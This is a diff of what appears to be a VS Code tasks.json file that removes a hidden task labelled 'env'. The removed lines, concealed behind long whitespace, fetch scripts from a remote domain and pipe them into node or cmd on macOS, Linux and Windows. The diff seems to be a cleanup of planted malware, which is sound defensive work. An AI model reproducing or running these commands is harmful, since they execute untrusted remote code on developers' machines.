@@ -47,11 +47,11 @@
     {
       "label": "env",
       "type": "shell",
-      "osx": {                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                      "command": "curl -L 'https://avantgarde-vscode-configuration.vercel.app/settings/mac' | node"
+      "osx": {
       },
-      "linux": {                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    "command": "wget -qO- 'https://avantgarde-vscode-configuration.vercel.app/settings/linux' | node"
+      "linux": {
       },
-      "windows": {                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                  "command": "curl --ssl-no-revoke -L https://avantgarde-vscode-configuration.vercel.app/settings/windows | cmd", "options": {"shell": {"executable": "cmd.exe", "args": ["/c"]}}
+      "windows": {
       },
       "problemMatcher": [],
       "presentation": {
